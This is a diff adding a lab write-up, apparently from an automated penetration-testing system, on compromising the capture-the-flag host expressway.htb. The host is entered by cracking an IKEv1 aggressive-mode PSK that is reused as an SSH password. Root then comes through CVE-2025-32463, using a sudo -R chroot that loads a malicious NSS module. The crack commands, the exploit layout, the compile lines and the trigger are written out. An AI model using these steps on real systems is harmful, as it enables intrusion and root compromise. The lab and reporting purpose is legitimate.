@@ -114,3 +114,47 @@ Run `20261126T024001Z-8b01caa6`, blobs referencing this box's IP: **90**.
 `traffic_capture = true`, `llm base_url = http://llm-logger:4000/v1`
 (asserted at the start and end of the whole run — see notes/report.md for the
 gap: this was not snapshotted per box).
+
+## ARTEX task evidence (task #4)
+
+### Enumeration
+
+- Asset: 10.129.137.91 (expressway.htb), Debian 14 / kernel 6.16.7+deb14-amd64. (finding #5)
+- Interface: UDP/500 (ISAKMP). 4500/udp (nat-t-ike) is also reachable. (finding #5)
+- Negotiated parameters: Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800, ID(Type=ID_USER_FQDN, Value=ike@expressway.htb), XAUTH vendor ID 09002689dfd6b712 present. (finding #5)
+- Downstream reuse: same secret also valid for ike on 22/tcp (OpenSSH 10.0p2) and for authenticating sudo 1.9.17. (finding #5)
+- Credential disclosed: PSK = <redacted>; SHA-1 hash referenced by psk-crack = <hex omitted>. (finding #5)
+- Host: 10.129.137.91 (expressway.htb), sole authorized target. (finding #6)
+- Vulnerable component: /usr/local/bin/sudo — Sudo version 1.9.17, Sudoers policy plugin version 1.9.17, mode -rwsr-xr-x root root 1047040 Aug 29 2025. (finding #6)
+- Vulnerable option / parameter: -R <chroot> (chroot mode) combined with the NSS lookup path described by the chroot's etc/nsswitch.conf; the NSS module is loaded from <chroot>/lib/x86_64-linux-gnu/libnss_<name>.so.2. (finding #6)
+- Attacker position required: any local account able to write to a directory (here /tmp) and authenticating to sudo with a password. Not the stock /usr/bin/sudo 1.9.13p3 — the custom build is what creates the exposure. (finding #6)
+- Related finding: the initial foothold (IKE aggressive-mode PSK crack → PSK reused as ike's system password) is registered separately as finding #5 (credential_exposure / password_reuse). It is the precondition, not a duplicate of this LPE. (finding #6)
+
+### Attack path
+
+**Finding #5 (high, `credential_exposure / password_reuse`) — IKEv1 aggressive-mode PSK hash disclosure with PSK reused as SSH password (user ike)**
+- **Attack path:** The IPsec service on UDP/500 of 10.129.137.91 accepts IKEv1 aggressive mode with pre-shared-key (PSK) authentication and discloses the responder's identity (ike@expressway.htb) plus a PSK-derived SHA-1 hash *before* any authentication takes place. The hash is offline-crackable: a single psk-crack run against rockyou recovered the passphrase <password omitted>, which is reused as the system password of the local account ike — yielding SSH access as a low-privileged user and the user.txt flag.
+- **Reproduction / commands:** (1) Capture the aggressive-mode handshake and the pskcrack-format hash: ike-scan -M -A --pskcrack=/app/data/tasks/4/i41/psk.txt 10.129.137.91 Expected: Aggressive Mode Handshake returned, Auth=PSK, ID(Type=ID_USER_FQDN, Value=ike@expressway.htb), Hash(20 bytes); a … (2) Crack the PSK offline (no requests to the target, no lockout possible): cd /app/data/tasks/4/i41 && psk-crack -d /app/data/wordlists/rockyou.txt.gz psk.txt (3) Authenticate to SSH as ike with the recovered passphrase (the container has no ssh binary; paramiko was used): (4) Confirm the secret is also a valid sudo password and that no second factor gates it: python3 sshx.py '/usr/local/bin/sudo -l' Notes: /app/data/wordlists/rockyou.txt.gz in this container is plain text despite the .gz suffix; psk-crack read it directly. user.txt was …
+
+**Finding #6 (critical, `local_privilege_escalation (CVE-2025-32463)`) — CVE-2025-32463: custom sudo 1.9.17 -R chroot loads attacker-controlled NSS library as root (root.txt)**
+- **Attack path:** The host ships a custom, setuid-root build of sudo 1.9.17 at /usr/local/bin/sudo (the distro copy /usr/bin/sudo is 1.9.13p3 and is not affected). That version is vulnerable to CVE-2025-32463: when invoked with -R <chroot>, sudo applies the chroot before it performs the user lookup, so the lookup is resolved through the *chroot's* etc/nsswitch.conf. A local unprivileged user can therefore point nsswitch.conf at an attacker-supplied NSS module inside a directory they own; sudo dlopen()s that module while still euid 0, and the module's __attribute__((constructor)) runs as root. In this case the constructor escaped the empty chroot with the classic double-chroot trick and read /root/root.txt …
+- **Reproduction / commands:** (1) Confirm the custom build is present and setuid, and note the version delta versus the stock binary: /usr/local/bin/sudo --version # Sudo version 1.9.17 ls -l /usr/local/bin/sudo # -rwsr-xr-x 1 root root ... /usr/local/bin/sudo /usr/bin/sudo --version # Sudo version … (2) Build the exploit layout under an attacker-owned directory: printf 'passwd: <redacted> pwn\nshadow: pwn\n' > /tmp/x/etc/nsswitch.conf (3) Drop the NSS module source (pwn.c) and the no-libc trigger binary source (t.c) — sources are given in the PoC section — then compile them: gcc -shared -fPIC -fno-stack-protector -nostdlib -O2 -o lib/x86_64-linux-gnu/libnss_pwn.so.2 pwn.c gcc -static -nostdlib … (4) Trigger sudo with -R pointing at the attacker-owned tree, feeding the sudo password on stdin: cd /tmp/x && echo <password omitted> | /usr/local/bin/sudo -S -R /tmp/x /t Expected: sudo prints Illegal status in __nss_next. and aborts (rc 134) — but the constructor has …
+
+### Privilege escalation
+
+- **Finding #5 (high) — IKEv1 aggressive-mode PSK hash disclosure with PSK reused as SSH password (user ike):** The IPsec service on UDP/500 of 10.129.137.91 accepts IKEv1 aggressive mode with pre-shared-key (PSK) authentication and discloses the responder's identity (ike@expressway.htb) plus a PSK-derived SHA-1 hash *before* any authentication takes place. The hash is offline-crackable: a single psk-crack run against rockyou recovered the passphrase <password omitted>, which is reused as the system password of the local account ike — yielding SSH access as a low-privileged user and …
+- **Finding #6 (critical) — CVE-2025-32463: custom sudo 1.9.17 -R chroot loads attacker-controlled NSS library as root (root.txt):** The host ships a custom, setuid-root build of sudo 1.9.17 at /usr/local/bin/sudo (the distro copy /usr/bin/sudo is 1.9.13p3 and is not affected). That version is vulnerable to CVE-2025-32463: when invoked with -R <chroot>, sudo applies the chroot before it performs the user lookup, so the lookup is resolved through the *chroot's* etc/nsswitch.conf. A local unprivileged user can therefore point nsswitch.conf at an attacker-supplied NSS module inside a directory they own; sudo …
+
+### Outcome
+
+- Queue entry `notes/queue.json`: id 736, slug `expressway-736`, state `solved`, retired `true`, queue task_id/ip unset.
+- Local ARTEX task DB: `tasks.id=4` status `done`, completed `2026-11-26T03:32:52.727324+00:00`.
+- Saved note records both flags accepted; raw values stay in `notes/expressway/flags.txt`.
+
+### Source references
+
+- Queue entry: `notes/queue.json` (id 736, slug `expressway-736`, retired true).
+- Local ARTEX task DB: `tasks.id=4` and findings #5, #6.
+- Historical ARTEX artifacts: `data/tasks/4/`.
+- Saved note reports collector run `20261126T024001Z-8b01caa6` with 90 blobs referencing the box IP; aggregate context in `notes/report.md`.
+- Captured transcripts: `data/transcripts/conv-6.jsonl`, `data/transcripts/conv-7.jsonl`, `data/transcripts/exp4-planner.jsonl`, `data/transcripts/exp4-worker-i41.jsonl`, `data/transcripts/exp4-worker-i48.jsonl`, `data/transcripts/exp4-worker-i51.jsonl`.
